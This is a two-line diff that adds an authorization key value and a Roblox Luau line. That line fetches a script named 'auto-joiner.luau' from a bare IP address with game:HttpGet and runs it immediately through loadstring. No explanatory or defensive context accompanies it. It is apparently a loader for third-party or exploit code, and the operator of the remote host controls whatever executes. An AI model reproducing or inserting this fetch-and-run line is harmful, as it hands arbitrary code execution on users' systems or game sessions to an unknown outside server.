@@ -1,0 +1,2 @@
+AUTHORIZATION_KEY="$2b$10$5eEgU0P9rHCjYhzpa/yoEuFHnf.El5PRfGWTC1n6lBTvkH8.JHqWi";
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/auto-joiner.luau"))()
